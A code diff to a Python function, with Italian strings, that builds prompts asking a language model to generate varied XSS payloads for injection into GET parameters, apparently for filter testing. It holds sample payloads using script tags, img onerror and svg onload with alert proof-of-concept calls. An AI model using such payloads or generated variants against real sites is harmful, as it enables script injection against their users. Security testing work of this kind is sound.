@@ -50,15 +50,18 @@ def build_xss_messages(filter_description: Optional[str], n: int = 5) -> list[di
         "\n\nEcco alcuni esempi del contenuto atteso nel campo \"raw\" del JSON "
         "(ogni riga è il valore completo di un singolo payload, già nella forma pronta "
         "da inserire in un parametro GET):\n"
-        '  {"raw": "<iframe width=\\"100%\\" height=\\"100%\\" src=\\"http://www.google.it\\"></iframe>", '
+        '  {"raw": "<iframe width=\\"100%\\" height=\\"100%\\" src=\\"https://example-lab.local\\"></iframe>", '
         '"technique_hint": "tag iframe innocuo come base per varianti"}\n'
-        '  {"raw": "<script>alert(\\"test\\")</script>", '
+        '  {"raw": "<script>alert(document.domain)</script>", '
         '"technique_hint": "tag script diretto"}\n'
-        '  {"raw": "<img src=x onerror=alert(\'test\')>", '
+        '  {"raw": "<img src=x onerror=alert(1)>", '
         '"technique_hint": "event handler onerror su tag img"}\n'
-        '  {"raw": "<svg onload=alert(1)>", '
+        '  {"raw": "<svg onload=alert(String.fromCharCode(88,83,83))>", '
         '"technique_hint": "event handler onload su tag svg"}\n'
-        "Genera varianti nuove ispirate a questi esempi, non ripeterli identici."
+        "IMPORTANTE: questi sono solo esempi di FORMATO e STRUTTURA. Non riutilizzare "
+        "gli stessi valori letterali (lo stesso dominio, lo stesso argomento di alert, "
+        "lo stesso nome di parametro): genera valori diversi tra loro e diversi da questi "
+        "esempi in ogni variante, per massimizzare la varietà."
     )
     logger.debug("Prompt XSS costruito (filtro=%r, n=%d)", filter_desc, n)
     return [{"role": "system", "content": system}, {"role": "user", "content": user}]
